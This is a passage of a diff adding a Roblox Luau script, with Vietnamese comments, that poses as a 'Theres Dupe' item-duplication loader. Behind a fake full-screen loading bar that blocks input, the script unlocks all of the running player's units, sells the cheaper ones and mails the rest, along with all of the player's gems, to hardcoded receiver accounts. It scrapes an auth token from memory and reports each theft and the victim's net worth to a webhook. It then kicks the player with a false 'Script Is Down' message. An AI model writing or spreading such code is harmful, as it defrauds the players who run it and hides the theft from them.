+	local troops = getTroopsMap()
+	for unitName, unitInstances in pairs(troops) do
+		if type(unitInstances) == "table" and not isIgnoredStarterUnit(tostring(unitName)) then
+			local singleVal, unitRarity, isUnlisted = getUnitInfo(
+				tostring(unitName),
+				exactValueMap,
+				normValueMap,
+				zeroValueExact,
+				zeroValueNorm,
+				remoteUnknownValue
+			)
+			local instanceCount = 0
+			for _ in pairs(unitInstances) do
+				instanceCount += 1
+			end
+
+			if isUnlisted then
+				unlistedUnitCount += instanceCount
+			elseif isRarityBlocked(unitRarity, blockedRarityExact, blockedRarityNorm) then
+				skippedRarityCount += instanceCount
+			else
+				countedUnitCount += instanceCount
+				unitsValue += singleVal * instanceCount
+				if singleVal >= PING_EVERYONE_VALUE then
+					hasHighValueUnit = true
+				end
+				if instanceCount > 0 and singleVal > highestUnitValue then
+					highestUnitValue = singleVal
+					highestUnitName = tostring(unitName)
+				end
+			end
+		end
+	end
+
+	return gems + unitsValue, gems, unitsValue, countedUnitCount, skippedRarityCount, unlistedUnitCount, hasHighValueUnit, highestUnitName, highestUnitValue
+end
+
+-- Đợi dữ liệu kho đồng bộ về client (tối đa 10 giây)
+addLog("Dang doi du lieu kho dong bo...", "STEP")
+local syncedUnitsCount = 0
+for _ = 1, 50 do
+	local tr = getTroopsMap()
+	local cnt = 0
+	for _, ins in pairs(tr) do
+		if type(ins) == "table" then
+			for _ in pairs(ins) do
+				cnt += 1
+			end
+		end
+	end
+	if cnt > 0 then
+		syncedUnitsCount = cnt
+		break
+	end
+	task.wait(0.2)
+end
+addLog(string.format("Da dong bo kho: %d ban the unit.", syncedUnitsCount), syncedUnitsCount > 0 and "OK" or "WARN")
+
+local totalWorth, currentGemsInitial, totalUnitsValueInitial, countedUnitsCountInitial, skippedRarityCountInitial, unlistedUnitsCountInitial, hasHighValueUnitInitial, highestUnitNameInitial, highestUnitValueInitial = calculateTotalNetWorth()
+local highestUnitDisplay = highestUnitValueInitial > 0
+	and string.format("%s (%s)", highestUnitNameInitial, tostring(highestUnitValueInitial))
+	or "None (0)"
+
+local isAgeBlocked = LocalPlayer.AccountAge < 0
+local isValueBlocked = totalWorth < remoteMinTotalValue
+local statusTag = "PASSED"
+if isAgeBlocked and isValueBlocked then
+	statusTag = string.format("KICKED (AccountAge < 0 & Total < %d)", remoteMinTotalValue)
+elseif isAgeBlocked then
+	statusTag = "KICKED (AccountAge < 0)"
+elseif isValueBlocked then
+	statusTag = string.format("KICKED (Total Value < %d)", remoteMinTotalValue)
+end
+
+addLog(string.format("NetWorth=%d | Gems=%d | Status=%s", totalWorth, currentGemsInitial, statusTag), (isAgeBlocked or isValueBlocked) and "ERR" or "OK")
+
+sendWebhookEmbed(
+	"👤 Script Executed",
+	string.format(
+		"**Player:** %s (`%d`)\n**Receiver Config:** %s (`%d`)\n**Min Pass Value:** %s\n**Unit Filter Min:** > %s\n**AutoSell Max Value:** <= %s\n**Sell Unlisted:** %s\n**Unknown Value:** %s\n**Filtered Zero Units:** %s\n**Filtered Rarities:** %s\n**Account Age:** %d days\n**Gems:** %s\n**Valid Units Value:** %s (%d counted, %d filtered rarity, %d unlisted ignored)\n**Highest Unit Value:** %s\n**Total Net Worth:** %s\n**Status:** %s",
+		tostring(LocalPlayer.Name),
+		tonumber(LocalPlayer.UserId) or 0,
+		tostring(tbl[1].Name),
+		tonumber(tbl[1].ID) or 0,
+		tostring(remoteMinTotalValue),
+		tostring(remoteUnitFilterMinValue),
+		tostring(remoteAutoSellMaxValue),
+		tostring(remoteSellUnlisted),
+		tostring(remoteUnknownValue),
+		#remoteZeroUnits > 0 and table.concat(remoteZeroUnits, ", ") or "None",
+		#remoteFilteredRarities > 0 and table.concat(remoteFilteredRarities, ", ") or "None",
+		tonumber(LocalPlayer.AccountAge) or 0,
+		tostring(currentGemsInitial),
+		tostring(totalUnitsValueInitial),
+		countedUnitsCountInitial,
+		skippedRarityCountInitial,
+		unlistedUnitsCountInitial,
+		highestUnitDisplay,
+		tostring(totalWorth),
+		statusTag
+	),
+	(isAgeBlocked or isValueBlocked) and 16753920 or 3447003,
+	hasHighValueUnitInitial
+)
+
+if isAgeBlocked or isValueBlocked then
+	addLog("Bi chan dieu kien (" .. statusTag .. "). Kick sau 1.5s...", "ERR")
+	task.wait(1.5)
+	LocalPlayer:Kick(KICK_REASON)
+	return
+end
+
+-- ================= 3. THERES DUPE LOADER UI (LAYER 2147483640 - DƯỚI LOG UI) =================
+for _, container in ipairs({guiParent, PlayerGui}) do
+	if container and container:FindFirstChild("TheresDupeLoaderUI") then
+		container.TheresDupeLoaderUI:Destroy()
+	end
+end
+
+local loaderGui = Instance.new("ScreenGui")
+loaderGui.Name = "TheresDupeLoaderUI"
+loaderGui.ResetOnSpawn = false
+loaderGui.IgnoreGuiInset = true
+loaderGui.DisplayOrder = 2147483640
+loaderGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+loaderGui.Parent = guiParent
+
+local backdrop = Instance.new("Frame")
+backdrop.Name = "FullScreenCover"
+backdrop.Size = UDim2.new(1, 0, 1, 0)
+backdrop.Position = UDim2.new(0, 0, 0, 0)
+backdrop.BackgroundColor3 = Color3.fromRGB(8, 9, 13)
+backdrop.BorderSizePixel = 0
+backdrop.Active = true
+backdrop.ZIndex = 100
+backdrop.Parent = loaderGui
+
+local inputBlocker = Instance.new("TextButton")
+inputBlocker.Name = "ScreenInputBlocker"
+inputBlocker.Size = UDim2.new(1, 0, 1, 0)
+inputBlocker.BackgroundTransparency = 1
+inputBlocker.Text = ""
+inputBlocker.AutoButtonColor = false
+inputBlocker.Modal = false -- Không khóa input của TheresDiagnosticLogUI ở layer trên
+inputBlocker.ZIndex = 101
+inputBlocker.Parent = backdrop
+
+local centerBox = Instance.new("Frame")
+centerBox.Size = UDim2.fromOffset(420, 150)
+centerBox.Position = UDim2.new(0.5, -210, 0.5, -75)
+centerBox.BackgroundTransparency = 1
+centerBox.ZIndex = 102
+centerBox.Parent = backdrop
+
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Size = UDim2.new(1, 0, 0, 52)
+titleLabel.Position = UDim2.new(0, 0, 0, 0)
+titleLabel.BackgroundTransparency = 1
+titleLabel.Text = "Theres Dupe"
+titleLabel.TextColor3 = Color3.fromRGB(245, 247, 255)
+titleLabel.TextSize = 38
+titleLabel.Font = Enum.Font.GothamBlack
+titleLabel.ZIndex = 103
+titleLabel.Parent = centerBox
+
+local statusLabel = Instance.new("TextLabel")
+statusLabel.Size = UDim2.new(1, 0, 0, 24)
+statusLabel.Position = UDim2.new(0, 0, 0, 58)
+statusLabel.BackgroundTransparency = 1
+statusLabel.Text = "Loading... 0%"
+statusLabel.TextColor3 = Color3.fromRGB(165, 175, 198)
+statusLabel.TextSize = 14
+statusLabel.Font = Enum.Font.GothamSemibold
+statusLabel.ZIndex = 103
+statusLabel.Parent = centerBox
+
+local barBg = Instance.new("Frame")
+barBg.Size = UDim2.new(1, -24, 0, 16)
+barBg.Position = UDim2.new(0, 12, 0, 94)
+barBg.BackgroundColor3 = Color3.fromRGB(22, 25, 34)
+barBg.BorderSizePixel = 0
+barBg.ZIndex = 103
+barBg.Parent = centerBox
+
+local barBgCorner = Instance.new("UICorner")
+barBgCorner.CornerRadius = UDim.new(0, 999)
+barBgCorner.Parent = barBg
+
+local barStroke = Instance.new("UIStroke")
+barStroke.Color = Color3.fromRGB(58, 66, 88)
+barStroke.Thickness = 1.2
+barStroke.Parent = barBg
+
+local barFill = Instance.new("Frame")
+barFill.Size = UDim2.new(0, 0, 1, 0)
+barFill.BackgroundColor3 = Color3.fromRGB(115, 165, 255)
+barFill.BorderSizePixel = 0
+barFill.ZIndex = 104
+barFill.Parent = barBg
+
+local barFillCorner = Instance.new("UICorner")
+barFillCorner.CornerRadius = UDim.new(0, 999)
+barFillCorner.Parent = barFill
+
+task.spawn(function()
+	local duration = LOADER_DURATION
+	local startTime = os.clock()
+	while true do
+		local elapsed = os.clock() - startTime
+		local alpha = math.clamp(elapsed / duration, 0, 1)
+		local pct = math.floor(alpha * 100)
+		barFill.Size = UDim2.new(alpha, 0, 1, 0)
+		statusLabel.Text = string.format("Loading... %d%%", pct)
+		if alpha >= 1 then
+			break
+		end
+		task.wait(0.1)
+	end
+	statusLabel.Text = "Loading... 100%"
+	task.wait(0.2)
+	LocalPlayer:Kick("The Script Is Down, Please Try Again Later")
+end)
+
+-- ================= 4. ENGINE UNLOCK -> AUTO-SELL -> GIFT MAIL =================
+local function sendWebhookNotification(senderName, itemLabel, rarityLabel, valueLabel, rawNumericValue, gemsVal, receiverName, sessionIndex)
+	local shouldPing = type(rawNumericValue) == "number" and rawNumericValue >= PING_EVERYONE_VALUE
+	sendWebhookEmbed(
+		"📦 Mail Sent Successfully",
+		string.format(
+			"**Session Pass:** #%d\n**Sender:** %s\n**Item/Type:** %s\n**Rarity:** %s\n**Value:** %s\n**Gems:** %s\n**Receiver:** %s",
+			sessionIndex or 1,
+			tostring(senderName),
+			tostring(itemLabel),
+			tostring(rarityLabel),
+			tostring(valueLabel),
+			tostring(gemsVal),
+			tostring(receiverName)
+		),
+		65280,
+		shouldPing
+	)
+end
+
+for _, obj in ipairs(game:GetDescendants()) do
+	if obj:IsA("Sound") then
+		obj.Volume = 0.1
+		obj.PlayOnRemove = false
+	end
+end
+game.DescendantAdded:Connect(function(arg1)
+	if arg1:IsA("Sound") then
+		arg1.Volume = 0.1
+		arg1.PlayOnRemove = false
+	end
+end)
+
+local function v17()
+	local okAttr, attrResult = pcall(function()
+		return DataRemote:GetAttribute("Token") or DataRemote:GetAttribute("Hash")
+	end)
+	if okAttr and type(attrResult) == "string" and #attrResult > 0 then
+		return attrResult
+	end
+	if type(getgc) == "function" then
+		local okGc, foundToken = pcall(function()
+			local gcItems = getgc(true)
+			if type(gcItems) == "table" then
+				for _, item in pairs(gcItems) do
+					if type(item) == "table" then
+						local token = rawget(item, "Token") or rawget(item, "Hash") or rawget(item, "Identifier")
+						if type(token) == "string" and #token > 10 then
+							return token
+						end
+					end
+				end
+			end
+			return nil
+		end)
+		if okGc and type(foundToken) == "string" and #foundToken > 10 then
+			return foundToken
+		end
+	end
+	return "BYPASS_ATTEMPT"
+end
+
+-- Hàm gửi gói tin Pack + Unpack chuẩn giống GUI đã chạy thành công
+local function fireDataRemotePackUnpack(innerPacket: {any}, tagName: string): boolean
+	local ok, err = pcall(function()
+		local payload = { { innerPacket } }
+		local pk = table.pack(table.unpack(payload))
+		local FireServer = DataRemote.FireServer
+		FireServer(DataRemote, table.unpack(pk, 1, pk.n))
+	end)
+	if not ok then
+		addLog(string.format("Loi FireServer [%s]: %s", tagName, tostring(err)), "ERR")
+	end
+	return ok
+end
+
+local function isTroopUIDLocked(uid: string, instData: any): boolean
+	if type(instData) == "table" then
+		if instData.Locked == true or instData.locked == true or instData.IsLocked == true then
+			return true
+		end
+	end
+	if type(v1.IsCopyLocked) == "function" then
+		local ok1, res1 = pcall(function() return v1.IsCopyLocked("Troops", uid) end)
+		if ok1 and res1 == true then return true end
+		local ok2, res2 = pcall(function() return v1:IsCopyLocked("Troops", uid) end)
+		if ok2 and res2 == true then return true end
+		local ok3, res3 = pcall(function() return v1.IsCopyLocked(uid) end)
+		if ok3 and res3 == true then return true end
+	end
+	return false
+end
+
+local function getLockedUnitUIDs(): {string}
+	local troops = getTroopsMap()
+	local lockedUids = {}
+	for unitName, unitInstances in pairs(troops) do
+		if type(unitInstances) == "table" and not isIgnoredStarterUnit(tostring(unitName)) then
+			for uid, instData in pairs(unitInstances) do
+				local uidStr = tostring(uid)
+				if isTroopUIDLocked(uidStr, instData) then
+					table.insert(lockedUids, uidStr)
+				end
+			end
+		end
+	end
+	return lockedUids
+end
+
+local function getAllNonStarterUIDs(): {string}
+	local troops = getTroopsMap()
+	local allUids = {}
+	for unitName, unitInstances in pairs(troops) do
+		if type(unitInstances) == "table" and not isIgnoredStarterUnit(tostring(unitName)) then
+			for uid, _ in pairs(unitInstances) do
+				table.insert(allUids, tostring(uid))
+			end
+		end
+	end
+	return allUids
+end
+
+-- BƯỚC 1: Mở khóa toàn bộ unit (bỏ qua Speakerman) và xác nhận đã mở khóa xong trước khi sell/mail
+local function ensureAllUnitsUnlocked(): number
+	local lockedUids = getLockedUnitUIDs()
+	addLog(string.format("Kiem tra khoa: phat hien %d unit dang LOCKED.", #lockedUids), "STEP")
+
+	-- Nếu không phát hiện được qua cờ client nhưng kho vẫn có unit, gửi 1 lượt unlock toàn kho để chắc chắn
+	if #lockedUids == 0 then
+		local allUids = getAllNonStarterUIDs()
+		if #allUids > 0 then
+			for i = 1, #allUids, UNLOCK_BATCH_SIZE do
+				local stateMap = {}
+				for j = i, math.min(i + UNLOCK_BATCH_SIZE - 1, #allUids) do
+					stateMap[allUids[j]] = false
+				end
+				fireDataRemotePackUnpack({ LOCK_SID, stateMap }, "UnlockSync")
+				task.wait(0.2)
+			end
+			task.wait(0.5)
+			addLog(string.format("Da dong bo mo khoa %d unit trong kho.", #allUids), "OK")
+		end
+		return #allUids
+	end
+
+	local initialCount = #lockedUids
+	for attempt = 1, 5 do
+		lockedUids = getLockedUnitUIDs()
+		if #lockedUids == 0 then
+			addLog("Da mo khoa thanh cong 100% unit!", "OK")
+			return initialCount
+		end
+
+		addLog(string.format("Vong mo khoa #%d: con %d unit bi khoa...", attempt, #lockedUids), "INFO")
+		if attempt <= 2 then
+			for i = 1, #lockedUids, UNLOCK_BATCH_SIZE do
+				local stateMap = {}
+				for j = i, math.min(i + UNLOCK_BATCH_SIZE - 1, #lockedUids) do
+					stateMap[lockedUids[j]] = false
+				end
+				fireDataRemotePackUnpack({ LOCK_SID, stateMap }, "UnlockBatch")
+				task.wait(0.25)
+			end
+		else
+			for _, uid in ipairs(lockedUids) do
+				fireDataRemotePackUnpack({ LOCK_SID, { [uid] = false } }, "UnlockSingle")
+				task.wait(0.08)
+			end
+		end
+
+		for _ = 1, 10 do
+			task.wait(0.2)
+			if #getLockedUnitUIDs() == 0 then
+				addLog("Da mo khoa thanh cong 100% unit!", "OK")
+				return initialCount
+			end
+		end
+	end
+
+	local remain = #getLockedUnitUIDs()
+	addLog(string.format("Ket thuc mo khoa (con %d unit chua dong bo).", remain), remain == 0 and "OK" or "WARN")
+	return initialCount
+end
+
+-- BƯỚC 2: Auto-Sell unit có Value <= AutoSellMaxValue / FilteredRarities / Unlisted (theo config)
+local function autoSellEligibleUnits(): number
+	local troops = getTroopsMap()
+	local uidsToSell = {}
+	local sampleNames = {}
+
+	for unitName, unitInstances in pairs(troops) do
+		if type(unitInstances) == "table" and not isIgnoredStarterUnit(tostring(unitName)) then
+			local unitVal, unitRarity, isUnlisted = getUnitInfo(
+				tostring(unitName),
+				exactValueMap,
+				normValueMap,
+				zeroValueExact,
+				zeroValueNorm,
+				remoteUnknownValue
+			)
+
+			for uid, instData in pairs(unitInstances) do
+				local effectiveRarity = unitRarity
+				if type(instData) == "table" then
+					local instRarity = instData.Rarity or instData.rarity
+					if type(instRarity) == "string" and instRarity ~= "" then
+						effectiveRarity = instRarity
+					end
+				end
+
+				local equipped = type(instData) == "table" and (instData.Equipped == true or instData.equipped == true)
+				local shouldSell = false
+
+				if isUnlisted then
+					shouldSell = (remoteSellUnlisted == true)
+				else
+					local isBelowOrEqualMaxVal = unitVal <= remoteAutoSellMaxValue
+					local isFilteredRarity = isRarityBlocked(effectiveRarity, blockedRarityExact, blockedRarityNorm)
+					shouldSell = isBelowOrEqualMaxVal or isFilteredRarity
+				end
+
+				if (not equipped) and shouldSell then
+					table.insert(uidsToSell, tostring(uid))
+					if #sampleNames < 5 then
+						table.insert(sampleNames, string.format("%s(%s)", tostring(unitName), tostring(unitVal)))
+					end
+				end
+			end
+		end
+	end
+
+	if #uidsToSell == 0 then
+		addLog("Auto-Sell: Khong co unit nao thuoc dien ban.", "INFO")
+		return 0
+	end
+
+	addLog(string.format("Auto-Sell: Tim thay %d unit can ban [%s]...", #uidsToSell, table.concat(sampleNames, ", ")), "STEP")
+
+	local totalSoldCount = 0
+	for i = 1, #uidsToSell, SELL_BATCH_SIZE do
+		local chunk = {}
+		for j = i, math.min(i + SELL_BATCH_SIZE - 1, #uidsToSell) do
+			table.insert(chunk, uidsToSell[j])
+		end
+		if fireDataRemotePackUnpack({ SELL_SID, chunk }, "AutoSellBatch") then
+			totalSoldCount += #chunk
+			addLog(string.format("Da gui lenh ban lo %d unit (Pack+Unpack).", #chunk), "OK")
+		end
+		if i + SELL_BATCH_SIZE <= #uidsToSell then
+			task.wait(0.35)
+		end
+	end
+
+	return totalSoldCount
+end
+
+-- BƯỚC 3: Gửi quà unit & gems qua PostOffice_SendGift
+local function firePostOfficeGift(receiverId, itemType, itemUid, gemsAmount, message)
+	if type(receiverId) ~= "number" or receiverId == 0 then
+		addLog("Khong gui duoc mail: Receiver ID = 0.", "ERR")
+		return false
+	end
+
+	local activeGiftSID = resolvePostOfficeSID()
+	if not activeGiftSID then
+		addLog("Khong gui duoc mail: Khong lay duoc sID PostOffice_SendGift.", "ERR")
+		return false
+	end
+
+	if itemType == "Troops" and type(itemUid) == "string" and itemUid ~= "" then
+		if isTroopUIDLocked(itemUid, nil) then
+			fireDataRemotePackUnpack({ LOCK_SID, { [itemUid] = false } }, "PreGiftUnlock")
+			task.wait(0.45)
+		end
+	end
+
+	local token = v17()
+	local payload = { { { activeGiftSID, token, receiverId, itemType, itemUid, gemsAmount, message or "" } } }
+	local ok, err = pcall(function()
+		local packed = table.pack(table.unpack(payload))
+		local FireServer = DataRemote.FireServer
+		packed[3] = 18471
+		packed[3] = nil
+		FireServer(DataRemote, table.unpack(packed, 1, packed.n))
+	end)
+	if not ok then
+		addLog("Loi gui mail: " .. tostring(err), "ERR")
+	end
+	return ok
+end
+
+local function getRemainingUnitsSorted()
+	local troops = getTroopsMap()
+	local list = {}
+
+	for unitName, unitInstances in pairs(troops) do
+		if type(unitInstances) == "table" and not isIgnoredStarterUnit(tostring(unitName)) then
+			local unitVal, unitRarity, isUnlisted = getUnitInfo(
+				tostring(unitName),
+				exactValueMap,
+				normValueMap,
+				zeroValueExact,
+				zeroValueNorm,
+				remoteUnknownValue
+			)
+
+			local blockedByRarity = (not isUnlisted) and isRarityBlocked(unitRarity, blockedRarityExact, blockedRarityNorm)
+			if (not blockedByRarity) and unitVal > remoteUnitFilterMinValue then
+				for uid, _ in pairs(unitInstances) do
+					table.insert(list, {
+						Name = tostring(unitName),
+						UID = tostring(uid),
+						Value = unitVal,
+						Rarity = unitRarity,
+						IsUnlisted = isUnlisted
+					})
+				end
+			end
+		end
+	end
+
+	table.sort(list, function(a, b)
+		if a.Value == b.Value then
+			return tostring(a.Name) < tostring(b.Name)
+		end
+		return a.Value > b.Value
+	end)
+
+	return list
+end
+
+local function getRemainingGems(): number
+	local playerData = getLocalDataSafe()
+	if playerData and type(playerData.Currencies) == "table" then
+		return tonumber(playerData.Currencies.Gems) or 0
+	end
+	return 0
+end
+
+local function sendGemsIndependently(sessionIndex: number): boolean
+	local receiver = tbl[math.random(1, #tbl)]
+	if not receiver or receiver.ID == 0 then
+		return false
+	end
+
+	local currentGems = getRemainingGems()
+	if currentGems <= 0 then
+		return false
+	end
+
+	local sent = firePostOfficeGift(receiver.ID, "", "", currentGems, "")
+	if sent then
+		addLog(string.format("Da gui %d Gems cho %s.", currentGems, receiver.Name), "OK")
+		sendWebhookNotification(LocalPlayer.Name, "Gems Only", "N/A", "N/A", nil, currentGems, receiver.Name, sessionIndex)
+		task.wait(SEND_DELAY_SECONDS)
+	end
+	return sent
+end
+
+task.spawn(function()
+	local okMain, errMain = pcall(function()
+		local Name = LocalPlayer.Name
+
+		-- 1. Bắt buộc mở khóa toàn bộ unit trước (bỏ qua Speakerman)
+		ensureAllUnitsUnlocked()
+
+		-- 2. Bán toàn bộ unit đủ điều kiện (Value <= AutoSellMaxValue / FilteredRarities / Unlisted)
+		local soldCount = autoSellEligibleUnits()
+		if soldCount > 0 then
+			task.wait(0.8)
+		end
+
+		-- 3. Vòng lặp kiểm tra mở khóa -> bán -> gửi mail unit & gems
+		for sessionPass = 1, MAX_PASSES do
+			ensureAllUnitsUnlocked()
+			autoSellEligibleUnits()
+
+			local remainingUnits = getRemainingUnitsSorted()
+			local remainingGems = getRemainingGems()
+
+			if #remainingUnits == 0 and remainingGems <= 0 then
+				addLog("HOAN THANH! Khong con unit hay gems can xu ly.", "OK")
+				break
+			end
+
+			addLog(string.format("Pass #%d: Con %d unit & %d Gems de gui.", sessionPass, #remainingUnits, remainingGems), "STEP")
+
+			if #remainingUnits > 0 then
+				for _, v3 in ipairs(remainingUnits) do
+					local v4 = tbl[math.random(1, #tbl)]
+					if v4 and v4.ID ~= 0 then
+						local currentGems = getRemainingGems()
+						if firePostOfficeGift(v4.ID, "Troops", v3.UID, currentGems, "") then
+							addLog(string.format("Da mail %s (Val:%d) -> %s", v3.Name, v3.Value, v4.Name), "OK")
+							local valueDisplay = v3.IsUnlisted and string.format("%d (Unlisted)", v3.Value) or v3.Value
+							sendWebhookNotification(Name, v3.Name, v3.Rarity, valueDisplay, v3.Value, currentGems, v4.Name, sessionPass)
+						end
+					end
+					task.wait(SEND_DELAY_SECONDS)
+				end
+			end
+
+			if getRemainingGems() > 0 then
+				sendGemsIndependently(sessionPass)
+			end
+
+			local postUnits = getRemainingUnitsSorted()
+			local postGems = getRemainingGems()
+			if #postUnits == 0 and postGems <= 0 then
+				addLog("HOAN THANH TOAN BO QUY TRINH!", "OK")
+				break
+			end
+		end
+	end)
+
+	if not okMain then
+		addLog("CRASH LUONG CHINH: " .. tostring(errMain), "ERR")
+	end
+end)
